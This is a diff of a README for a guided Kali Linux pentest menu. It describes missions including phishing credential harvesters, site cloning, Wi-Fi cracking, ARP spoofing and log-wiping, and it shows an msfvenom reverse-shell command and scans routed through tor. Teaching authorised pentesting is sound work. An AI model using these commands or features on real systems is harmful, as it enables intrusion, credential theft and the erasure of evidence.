@@ -1,95 +1,245 @@
-# 🔐 LAB — The Security Shed's Guided Pentest Toolkit
+# SHEDLABS — LAB TOOLKIT
 
-> **SMARTER THAN THE LOCK.**
+### makes Kali Linux feel like a cheat code.
 
-A mouse-clickable, guided command center for Kali Linux. Pick a mission from the menu — Metasploit listeners, phishing templates, Wi-Fi attacks, password cracking, proxying, trace-cleaning — and it walks you through it: asks for your details once, sets up the listeners/servers/ports for you, launches the tool, and tells you the next step.
+**made by ShedLabs · [@thesecurityshed](https://youtube.com/@thesecurityshed)**
 
-Built for the [Security Shed](https://www.youtube.com/@thesecurityshed) lab. **For education and testing YOUR OWN systems only.**
+Kali ships with 600+ tools and zero hand-holding. The Lab Toolkit is a guided
+terminal layer on top of it: **one command, a clickable menu, 27 missions** —
+you pick what you want to do, answer one or two questions, and the lab wires up
+everything (listeners, ports, wordlists, servers, proxies) while telling you
+*what it did, why, and what to do next*.
+
+No memorising flag soup. No fifteen-step setup rituals. No guessing.
 
 ---
 
-## ✨ What it does
+## The problem it solves
 
-| # | Mission | What it sets up for you |
-|---|---------|------------------------|
-| 1–2 | Metasploit listener / port scan | handler `.rc`, payload options, tmux pane launch |
-| 3 | Wifite | interface selection, auto-install |
-| 4, 17 | Phishing harvester + template library | credential-logging server, Microsoft/Google/Wi-Fi portal templates |
-| 5 | Aircrack suite | monitor flip, channel/BSSID capture, kick + crack commands |
-| 6–8 | Hydra / SQLMap / Gobuster | target, service, wordlist prompts → launched |
-| 9 | Netcat listener | one-command listener |
-| 10 | **CLEAN TRACES** | wipes shell history, tmux scrollback, recent files, auth/sys logs |
-| 11 | **PROXIES** | tor + proxychains + MAC shuffle, one key |
-| 12 | **CONFIG** | set your defaults ONCE (IP, port, interface, wordlist) — reused everywhere |
-| 13–16 | nmap / tshark / john-hashcat / nikto | guided scan + crack flows |
-| 18 | Payload builder | msfvenom guided (linux/windows/android/mac) |
-| 19 | Tool installer | apt search + install |
-| 20 | Wordlist builder | base words + common mutations |
-| 21 | SSH tunnels | local / remote / socks forwards |
-| 22 | Bettercap | ARP-spoof session setup |
-| 23 | **HACK A DEVICE** | full guided flow: payload → listener → meterpreter session |
-| 24 | **CLONE A SITE** | clones any page, rewrites its form to your local harvester, serves it |
-
-## 🖱️ Clickable
-
-The menu is a `dialog` TUI docked at the **bottom of the terminal** — click any option with the mouse (tmux mouse mode on) or use the arrow keys.
-
-## 🚀 Install
+A real example. To fire a reverse shell the "raw Kali" way you need:
 
 ```bash
-# deps (Kali)
-sudo apt install -y dialog tmux xterm macchanger tor proxychains4
-
-# install the lab
-git clone https://github.com/YOUR-USERNAME/lab.git ~/lab-toolkit
-mkdir -p ~/bin
-cp ~/lab-toolkit/bin/lab ~/lab-toolkit/bin/lab-menu ~/lab-toolkit/bin/lab-lock ~/bin/
-cp ~/lab-toolkit/xterm_launch.sh ~/
-cp ~/lab-toolkit/.tmux.conf ~/ 2>/dev/null || true
-cp ~/lab-toolkit/.Xresources ~/ 2>/dev/null || true
-
-# go
-lab            # opens the styled lab terminals
-lab menu       # opens the lab + the guided menu
-lab status     # interfaces + tailnet status
-lab clean      # kills stray attack processes
-lab reset      # restores networking (NetworkManager etc.)
+msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=<your-ip> LPORT=4444 -f elf > payload.elf
+# then open msfconsole, use exploit/multi/handler, set payload, set LHOST,
+# set LPORT, set ExitOnSession, run... and only THEN the victim-side step.
 ```
 
-## ⚙️ Set your defaults once
+The lab way:
 
-`lab menu` → **CONFIG → SET DEFAULTS ONCE** — enter your IP, port, interface and wordlist. They're saved to `~/.lab_config` and every option pre-fills from then on.
+```
+lab menu
+→ 18 · PAYLOAD BUILDER
+→ payload type: reverse shell        → your IP: 192.168.1.50
+→ port: 4444
+→ done. payload.elf built, handler listening, instructions printed.
+```
 
-## 🧹 Clean traces
+Same result, four questions, no flag recall. That's the whole point of the lab:
+**the tool is still doing the real work — the lab just stops you from having to
+remember how to drive it.**
 
-Option **10** wipes shell history, tmux scrollback, recently-used files, auth/sys logs and lab artifacts on the box you run it on. Your opsec hygiene.
+---
 
-## 🧅 Proxying
+## Install (any fresh Kali)
 
-Option **11** installs/starts tor, configures proxychains to route through it (`socks5 127.0.0.1 9050`), and can shuffle your interface MAC:
 ```bash
-proxychains4 curl ifconfig.me   # check your tor exit IP
-proxychains4 nmap -sT TARGET    # scan through tor
-sudo macchanger -r wlan1        # randomize any interface
+git clone <your-repo-url> lab-release && cd lab-release
+chmod +x install.sh
+./install.sh
 ```
 
-## 🧰 Layout
+That's it. The installer:
+
+- detects your OS (Kali / Debian / Ubuntu)
+- installs missing dependencies (`dialog figlet xclip tmux xterm curl`)
+- installs the lab scripts to `~/bin`
+- installs the configs: `~/.tmux.conf`, `~/.Xresources`, `~/.dialogrc`
+  (existing files are backed up to `~/.lab-backup-<timestamp>` first)
+- asks a few defaults on first run (interfaces, target) → `~/.lab_config`
+- adds a **LAB MENU** launcher to your desktop
+- prints how to start
+
+Then:
+
+```bash
+lab menu          # the guided menu
+```
+
+Other flags: `./install.sh --dry-run` (show, don't touch) and
+`./install.sh --uninstall` (clean removal).
+
+---
+
+## What you get
+
+### 🎯 `lab menu` — the guided mission launcher
+
+A clickable, bottom-docked menu (mouse or arrow keys). 27 options:
+
+| # | Mission | What it does |
+|---|---------|--------------|
+| 1 | Metasploit — reverse-shell listener | starts `exploit/multi/handler` wired to your IP/port |
+| 2 | Metasploit — port scan | runs an MSF TCP scan against a target, shows open ports |
+| 3 | Wifite — Wi-Fi attack | guided wifite run (monitor mode, capture, crack) |
+| 4 | Phishing — credential harvester | spins up a local harvest page + listener, logs creds locally |
+| 5 | Aircrack — handshake capture | monitor-mode capture → aircrack-ng against a wordlist |
+| 6 | Hydra — brute-force a login | guided hydra (form or service) with a target + wordlist |
+| 7 | SQLMap — injection test | guided sqlmap against a URL (safe default risk levels) |
+| 8 | Gobuster — directory hunt | web directory brute-force with a wordlist |
+| 9 | Netcat — listener | `nc -lvnp` on the port of your choice |
+| 10 | **CLEAN TRACES** | wipes shell history + session logs |
+| 11 | **PROXIES** | tor / proxychains / Firefox-through-tor / MAC shuffle / IP check |
+| 12 | **CONFIG** | defaults, interfaces, tx power boost, reset |
+| 13 | NMAP — port scan | guided nmap (syn/connect/UDP/version/scripts/A) |
+| 14 | TSHARK — packet capture | capture on an interface with a save file |
+| 15 | JOHN / HASHCAT | crack a hash with the right mode picked for you |
+| 16 | NIKTO — web server scan | scans a target host for known issues |
+| 17 | PHISHING TEMPLATES | ready-made microsoft/google/wifi-portal pages + clone server |
+| 18 | PAYLOAD BUILDER | msfvenom guided — pick payload/IP/port, output + handler |
+| 19 | TOOL INSTALLER | search + install tools from the repos |
+| 20 | WORDLIST BUILDER | build targeted lists (passwords, usernames, dirs) |
+| 21 | TUNNELS | SSH local/remote forwards, SOCKS proxy, **scan via SSH**, **scan via tor** |
+| 22 | BETTERCAP | ARP spoof + sniff on your network |
+| 23 | HACK A DEVICE | payload + listener in one guided flow |
+| 24 | CLONE A SITE | pull any page and serve it as a template |
+| 25 | **BACK TO NORMAL** | kill listeners/tunnels/servers, stop tor, restore proxychains + Firefox prefs + MAC |
+| 26 | WATCH ME WORK | opens the OPS window (see below) |
+| 27 | HERMES CHAT | terminal link to an AI assistant (see below) |
+
+Every mission prints a short **"what it did / why / what's next"** recap when it
+finishes, so you're learning the tool, not just clicking it.
+
+### 🖱️ Right-click menu in *any* terminal
+
+tmux mouse mode is on. **Right-click any pane** → the LAB quick menu:
+`LAB MENU · LAB STATUS · CLEAN processes · BOOST TX POWER · BACK TO NORMAL ·
+WATCH ME WORK`. Click an item, done. No typing.
+
+### 📋 Copy-paste that actually works
+
+- **drag to select → release → it's on your clipboard** (tmux copy-pipe)
+- plain xterms: select = copy, **middle-click = paste**
+- `xclip` handles the clipboard plumbing
+
+### 👁️ The OPS window — watch the agent work
+
+The lab was built to be filmed and to be *visible*. `ops-ensure` opens a styled
+OPS terminal that stamps `[AGENT CONNECTED]` / `[AGENT DISCONNECTED]`, and any
+remote agent work can be routed through `ops_run "<command>"` so every command
+types itself out live on screen. `WATCH ME WORK` (menu 26) opens it.
+
+### 🤖 HERMES CHAT — talk to an AI from the terminal
+
+`lab-chat` is a terminal chat client (SECURITY SHED branded) that talks to an
+OpenAI-compatible endpoint (default `127.0.0.1:8645`, easily re-pointed).
+Type `you ▸`, get `hermes ▸` replies — no browser, no phone, camera-ready.
+Menu 27 opens it; `/exit` leaves.
+
+### 🎨 The branding
+
+`lab-logo` prints the SECURITY SHED wordmark (white/purple ASCII, the mural
+palette) with the `SMARTER THAN THE LOCK` tagline. It's used by the chat
+window, the OPS window, and the install banner. The `.dialogrc` kills dialog's
+default blue box for a black/green/white lab theme.
+
+### 🧹 The reset button
+
+The lab will happily start listeners, change your MAC, route Firefox through
+tor and leave a web server running. **25 · BACK TO NORMAL** undoes all of it in
+one click — listeners killed, tunnels closed, tor stopped, proxychains
+restored, Firefox prefs cleared, MAC back to the original. Safe to hammer.
+
+### 🕶️ The honest proxy story
+
+The PROXIES menu is deliberately honest about what tor does and doesn't do:
+
+- starting the tor daemon alone routes **nothing** — only
+  `proxychains4 <command>` (or a SOCKS-aware app) actually routes
+- the menu's **CHECK** option shows your real IP vs your tor exit IP
+  (`api.ipify.org` — ifconfig.me blocks tor exits)
+- nmap through proxychains works as `-sT -Pn -n` only (raw sockets don't proxy)
+- SSH tunnels are offered as the quieter alternative
+
+No fake-anonymous promises. That's the point of the lab.
+
+---
+
+## How it makes Kali easy — the five big wins
+
+1. **No flag recall.** Every tool is fronted by prompts that build the command
+   for you — and print the command so you learn it by seeing it.
+2. **No setup rituals.** Listeners, servers, wordlists, monitor mode: the lab
+   starts them, and BACK TO NORMAL cleans them.
+3. **One interface.** Everything lives in the same clickable menu — missions,
+   config, proxies, cleanup, helpers. Muscle memory in an afternoon.
+4. **Visible learning.** The commands run on screen, the recaps explain them,
+   and the OPS window can show an agent doing the same things live.
+5. **Safe by default.** Targets default to `127.0.0.1`, demoes are built for
+   your own lab network, and the ethics line is in the installer's face.
+
+---
+
+## Configuration
+
+First run writes `~/.lab_config`:
+
+```bash
+IFACE=wlan0      # client interface
+MON=wlan1        # monitor interface
+TARGET=127.0.0.1 # default target
+```
+
+Change any time from the menu (12 · CONFIG).
+
+---
+
+## Layout
 
 ```
-lab/                 # the lab
-├── bin/
-│   ├── lab          # one-command lab control (setup/status/clean/reset/menu)
-│   ├── lab-menu     # the guided, clickable toolkit
-│   └── lab-lock     # guardian: keeps the lab panes alive + pinned
-├── xterm_launch.sh  # styled terminal launcher (setsid/nohup, 9pt 90-col)
-├── .tmux.conf       # tmux: mouse on, styled status bar, copyright footer
-└── .Xresources      # xterm styling
+~/bin/lab          the entry point — `lab menu`, `lab status`
+~/bin/lab-menu     the 27-mission guided wizard
+~/bin/lab-lock     guardian: keeps your tmux sessions alive
+~/bin/lab-chat     the terminal AI chat client
+~/bin/lab-logo     SECURITY SHED wordmark
+~/bin/ops-ensure   OPS window + agent connect/disconnect stamps
+~/bin/ops_run      run a command visibly in the OPS window
+~/.tmux.conf       mouse mode, right-click menu, status bar
+~/.Xresources      select-to-clipboard, middle-click paste
+~/.dialogrc        the black/green dialog theme
+~/.lab_config      your defaults
 ```
 
-## 🧯 Ethical line
+---
 
-This toolkit is for **your own lab, your own devices, and written-permission testing only**. Phishing templates clone test pages; Wi-Fi attacks target your own access point; the hack-a-device flow carries a permission warning. Offensive capability is defensive knowledge — use it like the lock it is.
+## Troubleshooting
 
-## 📺
+- **Right-click menu doesn't pop** — you're not in tmux, or tmux needs the conf
+  reloaded: `tmux source-file ~/.tmux.conf`
+- **Menu covers the screen** — it's bottom-docked and size-aware; shrink the
+  window and it shrinks with it
+- **xclip errors in tmux panes** — the copy bindings carry the X env; if you
+  launched tmux from a non-X session, restart it from your terminal
+- **dialog looks blue** — the theme lives in `~/.dialogrc`; deleting the file
+  returns you to the default look
+- **tor "doesn't seem to do anything"** — correct. read the proxy section above.
 
-The lab behind [The Security Shed](https://www.youtube.com/@thesecurityshed) — Wi-Fi cracking, OSINT and more, filmed live.
+---
+
+## Ethics — read this once
+
+The Lab Toolkit exists for one reason: **learning to defend.** Point it at your
+own machines, your lab VMs, your home network, and sanctioned practice targets
+(TryHackMe, HackTheBox, your own gear). The tools are the same ones used in
+real attacks — running them against systems you don't own is illegal in most
+places and it's not what this project is for.
+
+> **defence first. smart as a lock, smarter than the lock.**
+
+---
+
+## License
+
+MIT — use it, change it, learn from it. Credit ShedLabs / @thesecurityshed if
+it earns you anything.
+
+Made with the lab, in the lab. 🎬
